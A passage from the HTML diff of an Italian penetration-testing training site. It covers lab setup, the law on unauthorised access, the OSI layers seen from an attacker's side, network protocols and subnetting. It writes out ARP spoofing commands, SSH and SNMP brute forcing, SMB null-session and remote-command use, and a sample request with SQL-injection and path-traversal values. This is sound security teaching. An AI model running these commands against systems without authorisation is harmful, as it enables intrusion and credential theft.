+  <pre><code><span class="cm"># Crea una NAT Network (per accesso internet controllato)</span>
+VBoxManage natnetwork add --netname pentestnet --network "10.0.2.0/24" --enable
+
+<span class="cm"># Crea una Host-Only Network (per traffico isolato)</span>
+VBoxManage hostonlyif create
+VBoxManage hostonlyif ipconfig vboxnet0 --ip 192.168.56.1 --netmask 255.255.255.0
+
+<span class="cm"># Per ogni VM: imposta adattatore 1 su Host-Only (vboxnet0)
+# Fallo dalla GUI VirtualBox: Settings > Network > Adapter 1 > Host-only</span></code></pre>
+
+  <h2>Setup Kali Linux</h2>
+  <div class="code-header"><span>bash — Kali post-install</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># Aggiorna tutto</span>
+sudo apt update && sudo apt full-upgrade -y
+
+<span class="cm"># Installa tool aggiuntivi essenziali</span>
+sudo apt install -y \
+  gobuster ffuf feroxbuster \
+  bloodhound neo4j \
+  crackmapexec \
+  enum4linux-ng \
+  seclists \
+  dirsearch \
+  ligolo-ng \
+  chisel \
+  evil-winrm
+
+<span class="cm"># SecLists: la wordlist più usata nel mondo del pentesting</span>
+sudo apt install seclists
+<span class="cm"># oppure:</span>
+git clone https://github.com/danielmiessler/SecLists /opt/SecLists
+
+<span class="cm"># Crea struttura cartelle di lavoro</span>
+mkdir -p ~/engagements/{recon,scanning,exploitation,post,loot,report}
+mkdir -p ~/tools</code></pre>
+
+  <h2>Web app vulnerabili in Docker (su Ubuntu host)</h2>
+  <div class="code-header"><span>bash — Docker targets</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># Installa Docker</span>
+sudo apt install docker.io docker-compose -y
+sudo usermod -aG docker $USER
+
+<span class="cm"># DVWA (Damn Vulnerable Web Application)</span>
+docker run -d -p 8080:80 vulnerables/web-dvwa
+
+<span class="cm"># WebGoat (OWASP)</span>
+docker run -d -p 8081:8080 webgoat/goat-and-wolf
+
+<span class="cm"># Juice Shop (OWASP, più moderno)</span>
+docker run -d -p 3000:3000 bkimminich/juice-shop
+
+<span class="cm"># bWAPP</span>
+docker run -d -p 8082:80 raesene/bwapp</code></pre>
+
+  <div class="callout info">
+    <div class="callout-icon">ℹ️</div>
+    <div class="callout-content">
+      <strong>Sul MacOS</strong>
+      Usa il Mac per: prendere appunti (Obsidian), scrivere report, accedere alla documentazione, e come "vittima" controllata su rete locale di test. Non installare Kali su Mac — l'hardware Apple ha spesso driver problematici per le schede di rete in modalità monitor.
+    </div>
+  </div>
+
+  <div class="page-nav">
+    <div></div>
+    <div class="page-nav-btn right" onclick="showPage('legal')">
+      <div class="nav-btn-label">Prossimo →</div>
+      <div class="nav-btn-title">Etica e aspetti legali</div>
+    </div>
+  </div>
+</div>
+
+<!-- LEGAL -->
+<div class="page" id="page-legal">
+  <h1>Etica e aspetti legali</h1>
+  <div class="page-meta">
+    <span class="tag tag-phase">Fondamentale</span>
+    <span class="tag tag-time">Leggi prima di tutto</span>
+  </div>
+
+  <div class="callout danger">
+    <div class="callout-icon">⚖️</div>
+    <div class="callout-content">
+      <strong>Legge italiana — Art. 615-ter c.p.</strong>
+      L'accesso abusivo a sistema informatico o telematico è reato punibile con reclusione fino a 3 anni, fino a 5 in presenza di aggravanti. Non importa che il sistema sia "insicuro" o "pubblicamente accessibile" — senza autorizzazione scritta è reato.
+    </div>
+  </div>
+
+  <h2>Il principio fondamentale</h2>
+  <p>Un white hat hacker opera <strong>sempre</strong> con autorizzazione esplicita, scritta, e firmata. Prima di toccare qualsiasi sistema che non sia il tuo, devi avere un documento che specifica: cosa puoi testare, come, quando, e da dove.</p>
+
+  <h2>Dove puoi esercitarti legalmente</h2>
+  <ul>
+    <li><strong>Il tuo lab virtuale</strong> — VM che hai creato tu, nessuna restrizione</li>
+    <li><strong>HackTheBox, TryHackMe, VulnHub</strong> — piattaforme dedicate con permesso implicito</li>
+    <li><strong>Bug Bounty programs</strong> — HackerOne, Bugcrowd: scope definito e autorizzazione esplicita</li>
+    <li><strong>CTF (Capture The Flag)</strong> — competizioni dove tutto è permesso nell'ambiente di gioco</li>
+    <li><strong>Contratti di penetration test</strong> — con ROE (Rules of Engagement) firmate</li>
+  </ul>
+
+  <h2>Documenti necessari per un engagement reale</h2>
+  <table>
+    <tr><th>Documento</th><th>Contenuto</th></tr>
+    <tr><td><strong>Statement of Work</strong></td><td>Cosa viene testato, obiettivi, deliverable</td></tr>
+    <tr><td><strong>Rules of Engagement</strong></td><td>Orari, metodi consentiti, cosa è fuori scope</td></tr>
+    <tr><td><strong>Authorization Letter</strong></td><td>Permesso firmato dal proprietario del sistema</td></tr>
+    <tr><td><strong>NDA</strong></td><td>Non divulgare vulnerabilità trovate</td></tr>
+  </table>
+
+  <h2>Responsabilità come white hat</h2>
+  <ul>
+    <li><strong>Segnala tutto.</strong> Ogni vulnerabilità trovata va documentata e comunicata al cliente, anche quelle fuori scope</li>
+    <li><strong>Non esfiltrate dati reali.</strong> Prova l'accesso, fai screenshot, non scaricare dati personali di utenti</li>
+    <li><strong>Minimal footprint.</strong> Causa il minimo impatto possibile sui sistemi in produzione</li>
+    <li><strong>Protezione dei dati.</strong> I log e le prove dell'engagement vanno cifrati e conservati in sicurezza</li>
+  </ul>
+
+  <div class="page-nav">
+    <div class="page-nav-btn" onclick="showPage('setup')">
+      <div class="nav-btn-label">← Precedente</div>
+      <div class="nav-btn-title">Setup del laboratorio</div>
+    </div>
+    <div class="page-nav-btn right" onclick="showPage('osi')">
+      <div class="nav-btn-label">Prossimo →</div>
+      <div class="nav-btn-title">Modello OSI & TCP/IP</div>
+    </div>
+  </div>
+</div>
+
+<!-- OSI PAGE -->
+<div class="page" id="page-osi">
+  <h1>Modello OSI & TCP/IP</h1>
+  <div class="page-meta">
+    <span class="tag tag-phase">Fase 0</span>
+    <span class="tag tag-time">1–2 settimane</span>
+  </div>
+
+  <p>Il modello OSI non è una lista da memorizzare — è una mappa degli attacchi. Ogni layer ha vulnerabilità specifiche. Un attaccante pensa in termini di layer.</p>
+
+  <h2>I 7 layer visti offensivamente</h2>
+  <div class="osi-layers">
+    <div style="display:grid;grid-template-columns:32px 80px 1fr 1fr;background:var(--bg4);border-bottom:1px solid var(--border)">
+      <div style="padding:8px;text-align:center;font-family:'JetBrains Mono',monospace;font-size:10px;color:var(--text3);">#</div>
+      <div style="padding:8px;font-family:'JetBrains Mono',monospace;font-size:10px;color:var(--text3);">LAYER</div>
+      <div style="padding:8px;font-size:10px;color:var(--text3);border-left:1px solid var(--border);">DATI TRASPORTATI</div>
+      <div style="padding:8px;font-size:10px;color:var(--text3);border-left:1px solid var(--border);">ATTACCHI TIPICI</div>
+    </div>
+    <div class="osi-layer">
+      <div class="osi-num">7</div>
+      <div class="osi-name" style="color:var(--red)">Application</div>
+      <div class="osi-data">HTTP, DNS, FTP, SMTP</div>
+      <div class="osi-attack" style="color:var(--red);font-size:11px">SQLi, XSS, RCE, SSRF, XXE</div>
+    </div>
+    <div class="osi-layer">
+      <div class="osi-num">6</div>
+      <div class="osi-name" style="color:var(--amber)">Presentation</div>
+      <div class="osi-data">Encoding, cifratura, compressione</div>
+      <div class="osi-attack" style="color:var(--amber);font-size:11px">SSL stripping, encoding bypass</div>
+    </div>
+    <div class="osi-layer">
+      <div class="osi-num">5</div>
+      <div class="osi-name" style="color:var(--amber)">Session</div>
+      <div class="osi-data">Sessioni, token, autenticazione</div>
+      <div class="osi-attack" style="color:var(--amber);font-size:11px">Session hijacking, CSRF, replay</div>
+    </div>
+    <div class="osi-layer">
+      <div class="osi-num">4</div>
+      <div class="osi-name" style="color:var(--blue)">Transport</div>
+      <div class="osi-data">Segmenti TCP/UDP, porte</div>
+      <div class="osi-attack" style="color:var(--blue);font-size:11px">Port scan, SYN flood, RST injection</div>
+    </div>
+    <div class="osi-layer">
+      <div class="osi-num">3</div>
+      <div class="osi-name" style="color:var(--blue)">Network</div>
+      <div class="osi-data">Pacchetti IP, routing</div>
+      <div class="osi-attack" style="color:var(--blue);font-size:11px">IP spoofing, ICMP tunneling, traceroute</div>
+    </div>
+    <div class="osi-layer">
+      <div class="osi-num">2</div>
+      <div class="osi-name" style="color:var(--purple)">Data Link</div>
+      <div class="osi-data">Frame Ethernet, MAC address</div>
+      <div class="osi-attack" style="color:var(--purple);font-size:11px">ARP spoofing, MAC flooding, VLAN hop</div>
+    </div>
+    <div class="osi-layer">
+      <div class="osi-num">1</div>
+      <div class="osi-name" style="color:var(--text3)">Physical</div>
+      <div class="osi-data">Bit, segnali elettrici/ottici</div>
+      <div class="osi-attack" style="color:var(--text3);font-size:11px">Rogue AP, tap fisico, jamming</div>
+    </div>
+  </div>
+
+  <h2>Encapsulation — come nasce un pacchetto</h2>
+  <p>Quando il tuo browser manda una richiesta HTTP, ogni layer aggiunge il suo <strong>header</strong> ai dati del layer superiore. Questo si chiama encapsulation. Come attaccante, puoi intervenire a qualsiasi livello di questo processo.</p>
+
+  <div class="code-header"><span>schema — encapsulation TCP/IP</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code>[Dati HTTP]                                         ← Layer 7 (Application)
+[TCP header  | Dati HTTP]                           ← Layer 4 (Transport)
+  porta src: 54321, porta dst: 80
+  seq: 1000, ack: 0, flags: SYN
+[IP header   | TCP header | Dati HTTP]              ← Layer 3 (Network)
+  IP src: 10.0.0.5, IP dst: 93.184.216.34
+  TTL: 64, protocollo: 6 (TCP)
+[ETH header  | IP header  | TCP | Dati]             ← Layer 2 (Data Link)
+  MAC src: aa:bb:cc:dd:ee:ff
+  MAC dst: 11:22:33:44:55:66
+→ esce come bit sul cavo                            ← Layer 1 (Physical)</code></pre>
+
+  <h2>TCP — Three-way handshake e i flag</h2>
+  <p>TCP stabilisce una connessione con un handshake a tre vie. Ogni fase usa flag specifici che, se manipolati, aprono vettori d'attacco.</p>
+
+  <div class="code-header"><span>schema — handshake normale</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code>Client                          Server
+  |                               |
+  |──── SYN (seq=1000) ──────────>|   Client chiede connessione
+  |                               |
+  |<─── SYN-ACK (seq=2000,        |   Server accetta, manda il suo seq
+  |         ack=1001) ────────────|
+  |                               |
+  |──── ACK (ack=2001) ──────────>|   Connessione stabilita
+  |                               |
+  |    [dati possono fluire]       |</code></pre>
+
+  <h2>I flag TCP e il loro abuso</h2>
+  <table>
+    <tr><th>Flag</th><th>Significato</th><th>Abuso offensivo</th></tr>
+    <tr><td><code>SYN</code></td><td>Richiesta connessione</td><td>SYN flood: manda milioni di SYN senza ACK → esaurisce la tabella connessioni del server</td></tr>
+    <tr><td><code>ACK</code></td><td>Conferma ricezione</td><td>ACK scan: rileva firewall stateful vs stateless senza aprire connessioni</td></tr>
+    <tr><td><code>RST</code></td><td>Reset connessione</td><td>RST injection: forgi un RST con IP spoofed per abbattere connessioni altrui</td></tr>
+    <tr><td><code>FIN</code></td><td>Chiusura ordinata</td><td>FIN scan: porta chiusa risponde RST, porta aperta ignora (RFC 793)</td></tr>
+    <tr><td><code>PSH</code></td><td>Flush immediato buffer</td><td>XMAS scan: FIN+PSH+URG insieme — comportamento anomalo rilevabile</td></tr>
+    <tr><td><code>URG</code></td><td>Dati urgenti</td><td>Raramente usato legittimamente → traffico URG è spesso payload offensivo</td></tr>
+  </table>
+
+  <h2>TTL e OS fingerprinting</h2>
+  <p>Il campo TTL (Time To Live) nell'header IP identifica il sistema operativo mittente. Si decrementa di 1 ad ogni router attraversato. Quando arriva a 0, il router manda un ICMP "Time Exceeded" al mittente — principio su cui si basa traceroute.</p>
+
+  <div class="code-header"><span>TTL di default per OS</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code>Linux/Unix:     TTL = 64
+Windows:        TTL = 128
+Cisco IOS:      TTL = 255
+Solaris:        TTL = 255
+FreeBSD:        TTL = 64
+
+<span class="cm"># Se ricevi una risposta con TTL=55 e sai che ci sono 9 hop,
+# l'OS originale aveva TTL=64 → probabilmente Linux</span>
+
+<span class="cm"># Calcolo: TTL_partenza = TTL_ricevuto + numero_hop</span></code></pre>
+
+  <div class="code-header"><span>bash — traceroute e analisi TTL</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># traceroute standard (usa UDP su Linux, ICMP su Windows)</span>
+traceroute target.com
+
+<span class="cm"># traceroute con ICMP (bypassa alcuni firewall)</span>
+traceroute -I target.com
+
+<span class="cm"># traceroute con TCP porta 80 (bypassa firewall che bloccano UDP/ICMP)</span>
+traceroute -T -p 80 target.com
+
+<span class="cm"># Visualizza TTL con ping</span>
+ping -c 1 target.com | grep ttl</code></pre>
+
+  <h2>Checklist di questa sezione</h2>
+  <ul class="checklist" id="checklist-osi">
+    <li onclick="toggleCheck(this)"><div class="check-box"><svg width="10" height="8" viewBox="0 0 10 8" fill="none"><path d="M1 4L3.5 6.5L9 1" stroke="white" stroke-width="1.5" stroke-linecap="round"/></svg></div>Conosco i 7 layer OSI e i relativi vettori d'attacco</li>
+    <li onclick="toggleCheck(this)"><div class="check-box"><svg width="10" height="8" viewBox="0 0 10 8" fill="none"><path d="M1 4L3.5 6.5L9 1" stroke="white" stroke-width="1.5" stroke-linecap="round"/></svg></div>So spiegare l'encapsulation e decapsulation dei pacchetti</li>
+    <li onclick="toggleCheck(this)"><div class="check-box"><svg width="10" height="8" viewBox="0 0 10 8" fill="none"><path d="M1 4L3.5 6.5L9 1" stroke="white" stroke-width="1.5" stroke-linecap="round"/></svg></div>Conosco i flag TCP e il loro significato offensivo</li>
+    <li onclick="toggleCheck(this)"><div class="check-box"><svg width="10" height="8" viewBox="0 0 10 8" fill="none"><path d="M1 4L3.5 6.5L9 1" stroke="white" stroke-width="1.5" stroke-linecap="round"/></svg></div>So dedurre l'OS da un TTL</li>
+    <li onclick="toggleCheck(this)"><div class="check-box"><svg width="10" height="8" viewBox="0 0 10 8" fill="none"><path d="M1 4L3.5 6.5L9 1" stroke="white" stroke-width="1.5" stroke-linecap="round"/></svg></div>Ho eseguito traceroute analizzando ogni hop</li>
+  </ul>
+
+  <div class="page-nav">
+    <div class="page-nav-btn" onclick="showPage('legal')">
+      <div class="nav-btn-label">← Precedente</div>
+      <div class="nav-btn-title">Etica e aspetti legali</div>
+    </div>
+    <div class="page-nav-btn right" onclick="showPage('protocols')">
+      <div class="nav-btn-label">Prossimo →</div>
+      <div class="nav-btn-title">Protocolli fondamentali</div>
+    </div>
+  </div>
+</div>
+
+<!-- PROTOCOLS -->
+<div class="page" id="page-protocols">
+  <h1>Protocolli fondamentali</h1>
+  <div class="page-meta">
+    <span class="tag tag-phase">Fase 0</span>
+    <span class="tag tag-time">2–3 settimane</span>
+  </div>
+
+  <p>Ogni protocollo è stato progettato con uno scopo specifico — spesso senza considerare la sicurezza. Le vulnerabilità nascono esattamente in questi presupposti di fiducia.</p>
+
+  <h2>ARP — il protocollo senza autenticazione</h2>
+  <p>ARP (Address Resolution Protocol) risolve IP in MAC address. Il suo difetto fondamentale: <strong>è stateless e completamente senza autenticazione</strong>. Chiunque può mandare una risposta ARP non richiesta e avvelenare la cache di un host.</p>
+
+  <div class="code-header"><span>schema — come funziona ARP</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code>Host A vuole parlare con 192.168.1.10:
+
+1. A manda broadcast:
+   "Chi ha 192.168.1.10? Rispondimi a MAC aa:bb:cc"
+
+2. Host B risponde (unicast):
+   "Io ho 192.168.1.10, il mio MAC è dd:ee:ff"
+
+3. A salva in cache:
+   192.168.1.10  →  dd:ee:ff
+
+<span class="cm"># Il problema: B può rispondere anche senza essere interrogato.
+# Una risposta ARP non richiesta (gratuitous ARP) viene accettata lo stesso.</span></code></pre>
+
+  <div class="code-header"><span>bash — ARP spoofing con Bettercap</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># Avvia Bettercap (su Kali)</span>
+sudo bettercap -iface eth0
+
+<span class="cm"># Dentro la console Bettercap:</span>
+net.probe on                          <span class="cm"># scopri tutti gli host</span>
+net.show                              <span class="cm"># lista host trovati</span>
+set arp.spoof.targets 192.168.56.101  <span class="cm"># target da avvelenare</span>
+arp.spoof on                          <span class="cm"># avvia ARP poisoning</span>
+net.sniff on                          <span class="cm"># cattura il traffico</span>
+
+<span class="cm"># Con arpspoof (classico, due terminali)</span>
+sudo arpspoof -i eth0 -t 192.168.56.101 192.168.56.1   <span class="cm"># avvelena vittima</span>
+sudo arpspoof -i eth0 -t 192.168.56.1 192.168.56.101   <span class="cm"># avvelena gateway</span>
+sudo sysctl net.ipv4.ip_forward=1                       <span class="cm"># abilita forwarding</span></code></pre>
+
+  <h2>DNS — struttura e vulnerabilità</h2>
+  <p>DNS è la rubrica di internet. Converte nomi in IP. Opera su UDP porta 53 (TCP per risposte grandi e zone transfer). È fondamentale per la ricognizione: un DNS mal configurato regala la mappa completa dell'infrastruttura.</p>
+
+  <div class="code-header"><span>bash — DNS reconnaissance</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># Tipi di record DNS interessanti per un attaccante</span>
+dig A target.com           <span class="cm"># IPv4 address</span>
+dig AAAA target.com        <span class="cm"># IPv6 address</span>
+dig MX target.com          <span class="cm"># mail server → infrastruttura email</span>
+dig TXT target.com         <span class="cm"># SPF, DKIM, token, chiavi di verifica</span>
+dig NS target.com          <span class="cm"># nameserver → target per zone transfer</span>
+dig CNAME target.com       <span class="cm"># alias → rivela infrastruttura interna</span>
+dig SOA target.com         <span class="cm"># info amministratore zona</span>
+dig ANY target.com         <span class="cm"># tutti i record (spesso bloccato)</span>
+
+<span class="cm"># Zone Transfer — il jackpot: ottieni TUTTI i record del dominio</span>
+dig axfr target.com @ns1.target.com
+
+<span class="cm"># DNS bruteforce inverso</span>
+dnsrecon -d target.com -t axfr        <span class="cm"># prova zone transfer</span>
+dnsrecon -d target.com -t brt -D /opt/SecLists/Discovery/DNS/subdomains-top1million-5000.txt</code></pre>
+
+  <div class="callout warn">
+    <div class="callout-icon">⚠️</div>
+    <div class="callout-content">
+      <strong>DNS come canale di esfiltrazione</strong>
+      Molte organizzazioni filtrano HTTP/HTTPS ma lasciano passare il DNS. È possibile incapsulare dati arbitrari in query DNS verso un nameserver controllato dall'attaccante. Tool: dnscat2, iodine.
+    </div>
+  </div>
+
+  <h2>HTTP/S — anatomia di una richiesta</h2>
+  <div class="code-header"><span>HTTP request — ogni campo è un vettore d'attacco</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code>POST /api/login HTTP/1.1
+Host: target.com                        <span class="cm">← virtual hosting bypass, SSRF</span>
+Content-Type: application/json          <span class="cm">← Content-type confusion</span>
+Cookie: session=abc123; admin=<span class="fl">false</span>     <span class="cm">← session hijacking, tampering</span>
+Authorization: Bearer eyJhbGci...       <span class="cm">← JWT attacks</span>
+X-Forwarded-For: 127.0.0.1             <span class="cm">← IP whitelist bypass</span>
+X-Custom-Header: ../../etc/passwd       <span class="cm">← header injection</span>
+Referer: https://trusted.com           <span class="cm">← CSRF bypass</span>
+
+{<span class="st">"username"</span>:<span class="st">"admin' OR '1'='1"</span>, <span class="st">"password"</span>:<span class="st">"x"</span>}   <span class="cm">← SQLi nel body</span></code></pre>
+
+  <h2>SMB — la storia delle vulnerabilità</h2>
+  <p>SMB (Server Message Block) è il protocollo Windows per condivisione file e stampanti. Porta 445 TCP. La sua storia di vulnerabilità critiche è leggendaria — EternalBlue (MS17-010) ha alimentato WannaCry e NotPetya nel 2017.</p>
+
+  <div class="code-header"><span>bash — SMB enumeration</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># Nmap NSE scripts per SMB</span>
+nmap -p 445 --script smb-enum-shares,smb-enum-users target
+nmap -p 445 --script smb-vuln-ms17-010 target         <span class="cm"># test EternalBlue</span>
+nmap -p 445 --script smb-security-mode target         <span class="cm"># signing abilitato?</span>
+
+<span class="cm"># Null session (accesso senza credenziali)</span>
+smbclient -L //target -N
+smbclient //target/SHARE -N
+
+<span class="cm"># enum4linux-ng: enumerazione completa</span>
+enum4linux-ng -A target
+
+<span class="cm"># CrackMapExec: tutto-in-uno per SMB</span>
+crackmapexec smb 192.168.56.0/24        <span class="cm"># discovery subnet</span>
+crackmapexec smb target -u '' -p ''     <span class="cm"># null session</span>
+crackmapexec smb target -u user -p pass --shares      <span class="cm"># enum share</span>
+crackmapexec smb target -u user -p pass -x "whoami"   <span class="cm"># esegui comandi</span></code></pre>
+
+  <h2>SSH — configurazioni deboli</h2>
+  <div class="code-header"><span>bash — SSH reconnaissance e attacco</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># Banner grabbing — rivela versione</span>
+nc -nv target 22
+
+<span class="cm"># ssh-audit: analisi completa della configurazione</span>
+ssh-audit target
+<span class="cm"># Cerca: algoritmi deboli, versione obsoleta, root login</span>
+
+<span class="cm"># Nmap per algoritmi accettati</span>
+nmap -p 22 --script ssh2-enum-algos target
+
+<span class="cm"># Brute force (solo su sistemi autorizzati)</span>
+hydra -l root -P /opt/SecLists/Passwords/rockyou.txt ssh://target
+medusa -h target -u root -P wordlist.txt -M ssh -t 4
+
+<span class="cm"># Configurazioni SSH pericolose da cercare in /etc/ssh/sshd_config:</span>
+<span class="cm"># PermitRootLogin yes        ← root via SSH</span>
+<span class="cm"># PasswordAuthentication yes ← bruteforzabile</span>
+<span class="cm"># Protocol 1                 ← SSHv1 obsoleto e insicuro</span>
+<span class="cm"># PermitEmptyPasswords yes   ← no comment</span></code></pre>
+
+  <h2>SNMP — la miniera d'oro dimenticata</h2>
+  <div class="callout tip">
+    <div class="callout-icon">💡</div>
+    <div class="callout-content">
+      <strong>SNMP spesso ignorato nei pentest</strong>
+      SNMP v1 e v2c trasmettono la community string in chiaro su UDP 161. Con community "public" (default) puoi estrarre configurazione completa del dispositivo, routing table, lista processi, utenti del sistema.
+    </div>
+  </div>
+
+  <div class="code-header"><span>bash — SNMP enumeration</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># Brute force community string</span>
+onesixtyone -c /opt/SecLists/Discovery/SNMP/common-snmp-community-strings.txt target
+
+<span class="cm"># Dump completo con community "public"</span>
+snmpwalk -c public -v1 target
+snmpwalk -c public -v2c target
+
+<span class="cm"># MIB specifici interessanti</span>
+snmpwalk -c public -v1 target 1.3.6.1.2.1.25.4.2.1.2   <span class="cm"># processi</span>
+snmpwalk -c public -v1 target 1.3.6.1.4.1.77.1.2.25    <span class="cm"># utenti Windows</span>
+snmpwalk -c public -v1 target 1.3.6.1.2.1.4.34.1.3     <span class="cm"># indirizzi IP</span>
+
+<span class="cm"># snmp-check: output leggibile</span>
+snmp-check target -c public</code></pre>
+
+  <h2>Panoramica porte da tenere a mente</h2>
+  <table>
+    <tr><th>Porta</th><th>Protocollo</th><th>Note offensive</th></tr>
+    <tr><td><code>21</code></td><td>FTP</td><td>Credenziali in chiaro, anonymous login, bounce attack</td></tr>
+    <tr><td><code>22</code></td><td>SSH</td><td>Brute force, chiavi deboli, versioni obsolete</td></tr>
+    <tr><td><code>23</code></td><td>Telnet</td><td>Tutto in chiaro, ancora presente su IoT e switch</td></tr>
+    <tr><td><code>25</code></td><td>SMTP</td><td>User enumeration (VRFY/EXPN), open relay</td></tr>
+    <tr><td><code>53</code></td><td>DNS</td><td>Zone transfer, cache poisoning, tunneling</td></tr>
+    <tr><td><code>80/443</code></td><td>HTTP/S</td><td>Superficie enorme: tutte le web vulnerabilities</td></tr>
+    <tr><td><code>139/445</code></td><td>SMB</td><td>EternalBlue, relay, null session, pass-the-hash</td></tr>
+    <tr><td><code>161</code> UDP</td><td>SNMP</td><td>Community string default, dump config</td></tr>
+    <tr><td><code>389/636</code></td><td>LDAP</td><td>User enumeration, null bind, dump AD</td></tr>
+    <tr><td><code>3389</code></td><td>RDP</td><td>BlueKeep, brute force, credential spraying</td></tr>
+    <tr><td><code>5985/5986</code></td><td>WinRM</td><td>Evil-WinRM per lateral movement</td></tr>
+    <tr><td><code>1433</code></td><td>MSSQL</td><td>xp_cmdshell, sa:sa default</td></tr>
+    <tr><td><code>3306</code></td><td>MySQL</td><td>Credenziali default, UDF injection</td></tr>
+  </table>
+
+  <div class="page-nav">
+    <div class="page-nav-btn" onclick="showPage('osi')">
+      <div class="nav-btn-label">← Precedente</div>
+      <div class="nav-btn-title">Modello OSI & TCP/IP</div>
+    </div>
+    <div class="page-nav-btn right" onclick="showPage('subnetting')">
+      <div class="nav-btn-label">Prossimo →</div>
+      <div class="nav-btn-title">Subnetting & routing</div>
+    </div>
+  </div>
+</div>
+
+<!-- SUBNETTING -->
+<div class="page" id="page-subnetting">
+  <h1>Subnetting, CIDR & routing</h1>
+  <div class="page-meta">
+    <span class="tag tag-phase">Fase 0</span>
+    <span class="tag tag-time">1 settimana</span>
+  </div>
+
+  <p>Come attaccante, devi capire istantaneamente la struttura di una rete da una subnet mask. Devi sapere quanti host ci sono, qual è l'indirizzo di broadcast, e come si segmenta la rete — perché da questo dipende come navighi l'infrastruttura durante un engagement.</p>
+
+  <h2>Indirizzi IP — le basi</h2>
+  <p>Un indirizzo IPv4 è composto da 32 bit divisi in 4 ottetti. La subnet mask divide l'indirizzo in due parti: <strong>network portion</strong> (identica per tutti gli host nella stessa rete) e <strong>host portion</strong> (unica per ogni host).</p>
+
+  <div class="code-header"><span>schema — anatomia di un indirizzo IP</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code>IP:   192.168.1.100
+      11000000.10101000.00000001.01100100   (32 bit)
+
+Mask: 255.255.255.0   =   /24
+      11111111.11111111.11111111.00000000
+
+Network:  192.168.1.0      (primi 24 bit)
+Host range: 192.168.1.1  →  192.168.1.254   (254 host)
+Broadcast:  192.168.1.255   (tutti gli 1 nella host portion)</code></pre>
+
+  <h2>CIDR cheatsheet</h2>
+  <table>
+    <tr><th>CIDR</th><th>Subnet mask</th><th>Host utilizzabili</th><th>Esempio uso</th></tr>
+    <tr><td><code>/8</code></td><td>255.0.0.0</td><td>16.777.214</td><td>Grandi ISP, RFC1918: 10.0.0.0/8</td></tr>
+    <tr><td><code>/16</code></td><td>255.255.0.0</td><td>65.534</td><td>Campus, RFC1918: 172.16.0.0/16</td></tr>
+    <tr><td><code>/24</code></td><td>255.255.255.0</td><td>254</td><td>Rete ufficio, RFC1918: 192.168.x.0/24</td></tr>
+    <tr><td><code>/25</code></td><td>255.255.255.128</td><td>126</td><td>Subnet divisa in 2</td></tr>
+    <tr><td><code>/26</code></td><td>255.255.255.192</td><td>62</td><td>Subnet piccola</td></tr>
+    <tr><td><code>/27</code></td><td>255.255.255.224</td><td>30</td><td>Server farm piccola</td></tr>
+    <tr><td><code>/28</code></td><td>255.255.255.240</td><td>14</td><td>DMZ</td></tr>
+    <tr><td><code>/30</code></td><td>255.255.255.252</td><td>2</td><td>Link point-to-point</td></tr>
+    <tr><td><code>/32</code></td><td>255.255.255.255</td><td>1 (host singolo)</td><td>Route statica, loopback</td></tr>
+  </table>
+
+  <h2>Spazi IP privati (RFC 1918)</h2>
+  <div class="callout info">
+    <div class="callout-icon">ℹ️</div>
+    <div class="callout-content">
+      <strong>Importanza per il pentesting</strong>
+      Questi range non sono raggiungibili direttamente da internet. Incontrarli durante un engagement significa che sei dentro la rete interna o che hai trovato un SSRF che ti permette di enumerare la rete interna.
+    </div>
+  </div>
+  <ul>
+    <li><code>10.0.0.0/8</code> — Classe A privata (16 milioni di host)</li>
+    <li><code>172.16.0.0/12</code> — Classe B privata (da 172.16.0.0 a 172.31.255.255)</li>
+    <li><code>192.168.0.0/16</code> — Classe C privata (65k host)</li>
+    <li><code>127.0.0.0/8</code> — Loopback (localhost = 127.0.0.1)</li>
+    <li><code>169.254.0.0/16</code> — APIPA (link-local, autoassegnato senza DHCP)</li>
+  </ul>
+
+  <h2>Calcolo rapido di subnet a mente</h2>
+  <div class="code-header"><span>bash — ipcalc e calcoli</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># ipcalc: il miglior amico del pentester per le subnet</span>
+ipcalc 192.168.1.100/24
+ipcalc 10.10.110.0/23    <span class="cm"># subnet non standard → quanti host?</span>
+
+<span class="cm"># Output di ipcalc:</span>
+<span class="cm"># Network:   10.10.110.0/23</span>
+<span class="cm"># Netmask:   255.255.254.0</span>
+<span class="cm"># Broadcast: 10.10.111.255</span>
+<span class="cm"># Hosts/Net: 510</span>
+
+<span class="cm"># Calcola manualmente quanti host in un /23:</span>
+<span class="cm"># /23 = 32-23 = 9 bit per gli host = 2^9 - 2 = 510 host</span>
+
+<span class="cm"># Visualizza le route attive</span>
+ip route show
+route -n
+
+<span class="cm"># Identifica il gateway</span>
+ip route show | grep default</code></pre>
+
+  <h2>NAT e implicazioni offensive</h2>
+  <p>Il NAT (Network Address Translation) traduce IP privati in IP pubblici. Come attaccante esterno, vedi solo l'IP pubblico del router NAT — non i dispositivi interni. Ma trovare un SSRF, una vulnerabilità in un servizio esposto, o riuscire a entrare nella rete, ti permette di enumerare l'intero spazio privato.</p>
+
+  <div class="code-header"><span>bash — network discovery interno</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># Una volta dentro la rete, scopri la subnet attuale</span>
+ip addr show
+ifconfig
+
+<span class="cm"># Ping sweep della subnet (veloce)</span>
+nmap -sn 10.10.110.0/23
+
+<span class="cm"># Alternativa con fping (più veloce su subnet grandi)</span>
+fping -ag 10.10.110.0/23 2>/dev/null
+
+<span class="cm"># ARP scan (solo hosts attivi, bypass di firewall che bloccano ICMP)</span>
+arp-scan --localnet
